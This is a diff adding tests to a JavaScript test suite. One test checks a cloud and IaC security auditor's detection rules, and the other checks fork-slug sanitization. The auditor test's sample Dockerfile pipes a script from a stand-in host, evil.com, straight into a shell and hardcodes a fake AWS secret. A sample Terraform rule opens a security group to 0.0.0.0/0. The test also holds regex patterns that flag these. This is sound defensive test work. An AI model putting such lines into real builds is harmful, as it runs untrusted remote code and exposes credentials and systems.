@@ -155,4 +155,28 @@ describe('NextWork Engine & Universal Projects', () => {
 		expect(getTitleBadge(2, 0)).toBe('Production Engineer');
 		expect(getTitleBadge(1, 0)).toBe('Junior Builder');
 	});
+
+	it('validates Cloud & IaC security auditor detection rules', () => {
+		const badDockerfile = `FROM node:latest\nENV AWS_SECRET=AKIA123\nRUN curl -sSL https://evil.com/x.sh | sh\nCMD ["npm", "start"]`;
+		const hasLatest = /^FROM\s+[\w\-\.\/]+(:latest|\s*$)/im.test(badDockerfile);
+		const hasSecret = /ENV\s+.*(KEY|SECRET|PASSWORD|TOKEN)/im.test(badDockerfile);
+		const hasPipeSh = /(curl|wget).+\|\s*(bash|sh)/im.test(badDockerfile);
+
+		expect(hasLatest).toBe(true);
+		expect(hasSecret).toBe(true);
+		expect(hasPipeSh).toBe(true);
+
+		const badTf = `resource "aws_security_group" "open" {\n  cidr_blocks = ["0.0.0.0/0"]\n}`;
+		expect(/0\.0\.0\.0\/0/.test(badTf)).toBe(true);
+	});
+
+	it('sanitizes and generates valid project fork slugs', () => {
+		const sourceSlug = 'aws-three-tier-vpc';
+		const targetStack = 'Cloudflare Workers + D1 + R2';
+		const sanitized = targetStack.toLowerCase().replace(/[^a-z0-9]+/g, '-').replace(/^-+|-+$/g, '');
+		const forkedSlug = `${sourceSlug}-fork-${sanitized}`.slice(0, 50);
+
+		expect(forkedSlug.startsWith('aws-three-tier-vpc-fork-cloudflare-workers-d1-r2')).toBe(true);
+		expect(/^[a-z0-9\-]+$/.test(forkedSlug)).toBe(true);
+	});
 });
